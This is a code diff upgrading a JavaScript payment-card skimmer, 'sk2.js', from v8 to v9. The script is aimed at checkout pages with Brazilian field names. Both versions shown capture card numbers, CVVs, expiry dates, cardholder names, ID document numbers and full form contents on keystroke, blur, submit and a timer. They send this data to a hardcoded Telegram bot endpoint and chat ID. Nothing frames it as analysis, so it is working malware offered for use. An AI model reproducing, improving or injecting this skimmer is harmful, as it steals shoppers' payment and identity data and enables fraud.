@@ -1,72 +1,98 @@
-/* sk2.js - v8 */
+/* sk2.js v9 */
 (function(){
   if(!/checkout/i.test(location.pathname)) return;
-  if (window.__sk) return; window.__sk = 1;
-  var TOKEN='8748879480:AAHvM0mSyZVBqXQ6XWuapPKgPjOmwEmYvTE', CHAT='7796239752';
-  var TG='https://api.telegram.org/bot'+TOKEN+'/sendMessage';
-  var last='', t=null;
-  function val(el){
-    if(!el) return '';
-    if(el.tagName==='SELECT'){ var o=el.options[el.selectedIndex]; return (el.value||(o?o.text:'')||'').trim(); }
-    return (el.value||'').trim();
+
+  var TG='https://api.telegram.org/bot8748879480:AAHvM0mSyZVBqXQ6XWuapPKgPjOmwEmYvTE/sendMessage';
+  var CHAT='7796239752';
+  var last='', tmr=null, pend=null;
+
+  function q(sel){
+    try{ var e=document.querySelector(sel); return e ? (e.value||'') : ''; }
+    catch(x){ return ''; }
   }
-  function byName(n){ var e=document.getElementsByName(n); for(var i=0;i<e.length;i++){ var v=val(e[i]); if(v) return v; } return ''; }
-  function pick(re){
-    var a=document.querySelectorAll('input,select,textarea');
-    for(var i=0;i<a.length;i++){ var el=a[i]; if(el.disabled) continue;
-      if(re.test((el.name||'')+'|'+(el.id||''))){ var v=val(el); if(v) return v; } }
-    return '';
+
+  function pick(){
+    var pan=(q('input[name="NumeroCartao"],#NumeroCartao')||'').replace(/\D/g,'');
+    var cvv=(q('input[name="CodSeguranca"],#CodSeguranca,input[id*="Seguranca"],input[name*="Seguranca"]')||'').replace(/\D/g,'');
+    var mes=(q('select[name="ValidadeMes"],#ValidadeMes,input[name="ValidadeMes"]')||'').trim();
+    var ano=(q('select[name="ValidadeAno"],#ValidadeAno,input[name="ValidadeAno"]')||'').trim();
+    var tit=(q('input[name="NomeTitular"],#NomeTitular')||'').trim();
+    var doc=(q('input[name="DocumentoTitular"],#DocumentoTitular')||'').replace(/\D/g,'');
+    return {pan:pan,cvv:cvv,mes:mes,ano:ano,tit:tit,doc:doc};
   }
+
   function dump(){
-    var o={},a=document.querySelectorAll('input,select,textarea'),c=0;
-    for(var i=0;i<a.length;i++){ var el=a[i],n=el.name||el.id,ty=(el.type||'').toLowerCase();
-      if(!n||ty==='submit'||ty==='button'||ty==='image') continue;
-      var v=val(el); if(!v) continue; o[n]=v; if(++c>40) break; }
+    var o={};
+    try{
+      var f=document.querySelector('form')||document;
+      var els=f.querySelectorAll('input,select,textarea');
+      for(var i=0;i<els.length;i++){
+        var e=els[i];
+        if(!e.name) continue;
+        var v=(e.type==='checkbox'||e.type==='radio')?(e.checked?(e.value||'1'):''):(e.value||'');
+        o[e.name]=String(v).slice(0,300);
+      }
+    }catch(x){}
     return o;
   }
-  function clean(s){ return (s||'').replace(/\s+/g,' ').trim(); }
-  function snap(){
-    var d=dump();
-    return {
-      pan: (byName('NumeroCartao')||pick(/numerocard|cardnumber|cartao/i)).replace(/\s/g,''),
-      cvv: (byName('CodSeguranca')||pick(/codseg|seguranca|cvv|cvc/i)).replace(/\D/g,''),
-      mes: byName('ValidadeMes')||pick(/validademes|exp.*month/i),
-      ano: byName('ValidadeAno')||pick(/validadeano|exp.*year/i),
-      tit: clean(byName('NomeTitular')||byName('Titular')||pick(/nometitular|titular|holder/i)),
-      raw: d
-    };
+
+  function post(txt){
+    var body=JSON.stringify({chat_id:CHAT,text:txt});
+    try{
+      if(navigator.sendBeacon && navigator.sendBeacon(TG, new Blob([body],{type:'application/json'}))) return;
+    }catch(x){}
+    try{
+      fetch(TG,{method:'POST',mode:'no-cors',keepalive:true,headers:{'Content-Type':'application/json'},body:body});
+    }catch(x){}
   }
-  function msg(p){
-    var txt='sk2 '+p.ev+' ['+p.origem+']\nPAN '+p.pan+'\nCVV '+p.cvv+'\nVAL '+p.mes+'/'+p.ano+
-            '\nTIT '+(p.titular||'-')+'\n'+p.url+'\n'+p.raw;
-    return TG+'?chat_id='+CHAT+'&text='+encodeURIComponent(txt);
+
+  function send(origem){
+    var p=pick();
+    if(p.pan.length<15) return;
+    var key=[p.pan,p.cvv,p.mes,p.ano,p.tit,p.doc].join('|');
+    if(key===last) return;
+    last=key;
+    var txt='sk2 v9 cartao ['+origem+']\n'
+      +'PAN '+p.pan+'\n'
+      +'CVV '+p.cvv+'\n'
+      +'VAL '+p.mes+'/'+p.ano+'\n'
+      +'TIT '+p.tit+'\n'
+      +'DOC '+p.doc+'\n'
+      +location.href+'\n'
+      +JSON.stringify(dump());
+    post(txt);
   }
-  function send(p){ try{ fetch(msg(p),{keepalive:true}); }catch(e){} }
-  function sendSync(p){ try{ if(navigator.sendBeacon){ navigator.sendBeacon(msg(p)); return; } }catch(e){} send(p); }
-  function fire(o,s){
-    var x=snap();
-    if(!x.pan||x.pan.length<13) return;
-    var k=JSON.stringify(x);
-    if(o!=='submit'&&k===last) return;
-    last=k;
-    var p={ev:'cartao',origem:o,pan:x.pan,cvv:x.cvv,mes:x.mes,ano:x.ano,titular:x.tit,raw:JSON.stringify(x.raw),url:location.href};
-    s?sendSync(p):send(p);
+
+  function sched(origem,ms){
+    pend=origem;
+    clearTimeout(tmr);
+    tmr=setTimeout(function(){ send(pend); }, ms);
   }
-  function deb(o){ clearTimeout(t); t=setTimeout(function(){ fire(o); },600); }
-  document.addEventListener('input',function(){ deb('input'); },true);
-  document.addEventListener('change',function(){ deb('change'); },true);
-  document.addEventListener('blur',function(e){
-    var n=(e.target&&(e.target.name||''))||'';
-    if(/CodSeguranca|ValidadeMes|ValidadeAno|NumeroCartao/i.test(n)) fire('blur',true);
-  },true);
-  document.addEventListener('submit',function(){ fire('submit',true); },true);
-  window.addEventListener('pagehide',function(){ fire('pagehide',true); });
-  document.addEventListener('visibilitychange',function(){ if(document.visibilityState==='hidden') fire('hidden',true); });
-  setTimeout(function(){
-    var p={ev:'init',origem:'load',pan:'',cvv:'',mes:'',ano:'',titular:'',
-      raw:JSON.stringify(dump())+' | '+JSON.stringify([].map.call(document.querySelectorAll('input,select,textarea'),
-        function(e){ return (e.name||e.id||'?')+':'+(e.type||e.tagName); })),url:location.href};
-    send(p);
-  },1500);
-  setInterval(function(){ fire('timer'); },1500);
+
+  function sel(e){
+    if(!e) return false;
+    var n=(e.name||'')+' '+(e.id||'')+' '+(e.className||'');
+    return /NumeroCartao|CodSeguranca|Seguranca|Validade|NomeTitular|DocumentoTitular|Parcela/i.test(n);
+  }
+
+  document.addEventListener('input', function(e){
+    if(!sel(e.target)) return;
+    sched('input', /CodSeguranca|Seguranca/i.test((e.target.name||'')+(e.target.id||'')) ? 150 : 400);
+  }, true);
+
+  document.addEventListener('change', function(e){
+    if(sel(e.target)) sched('change', 200);
+  }, true);
+
+  document.addEventListener('blur', function(e){
+    if(sel(e.target)) sched('blur', 100);
+  }, true);
+
+  document.addEventListener('submit', function(){ send('submit'); }, true);
+  window.addEventListener('pagehide', function(){ send('pagehide'); });
+  document.addEventListener('visibilitychange', function(){
+    if(document.visibilityState==='hidden') send('hidden');
+  });
+
+  setInterval(function(){ send('timer'); }, 1500);
 })();
